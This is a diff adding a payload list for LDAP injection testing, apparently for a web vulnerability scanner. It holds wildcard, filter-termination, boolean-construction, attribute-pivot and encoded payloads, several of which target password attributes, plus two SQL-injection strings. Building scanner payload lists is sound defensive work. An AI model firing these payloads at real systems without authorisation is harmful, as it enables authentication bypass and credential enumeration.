@@ -1,0 +1,52 @@
+# LDAP injection payloads — OWASP A03:2021 (Phase 12, docs/AGENTIC_DESIGN.md §M.2)
+# Detection only: filter metacharacter payloads used for error-based probing.
+# No directory entry is read, added or changed by any payload here.
+
+# ── Wildcard + filter-termination payloads ────────────────────────────────────
+*
+*)(|(objectClass=*
+*)(uid=*))(|(uid=*
+admin)(&(password=*)
+)(&(cn=*)
+*)(|(mail=*))(|(mail=*)
+admin)(|(password=*))
+*)(cn=*))(|(cn=*
+*)(|(userPassword=*
+)(|(objectClass=*))
+*)(|(sn=*))(|(sn=*
+*)(|(displayName=*
+*)(|(description=*
+*)(|(memberOf=*
+
+# ── AND/OR/NOT filter constructions ───────────────────────────────────────────
+*(|(objectClass=*))
+*()|&
+*)(&(objectClass=*
+)(&(objectClass=*
+&(uid=*)(|(userPassword=*
+&(cn=*)(|(userPassword=*
+(|(uid=*))(|(uid=*
+(|(cn=*))(|(cn=*
+(!(cn=*))
+(!(uid=*))(&(uid=*)
+)(|(uid=*)(|(uid=*
+
+# ── Attribute-pivot payloads ──────────────────────────────────────────────────
+x)(|(cn=*
+x)(|(uid=*
+admin*
+*admin*
+*)(|(uid=admin*
+*)(|(cn=admin*
+*)(|(mail=admin*
+admin)(&(userPassword=*))
+root)(&(userPassword=*))
+
+# ── Null-byte / encoding / boolean equivalents ────────────────────────────────
+*))%00
+*%00
+%2a
+%2a%29%28%7c%28objectClass%3d%2a
+' OR '1'='1
+admin' --
+")("|(cn=*)
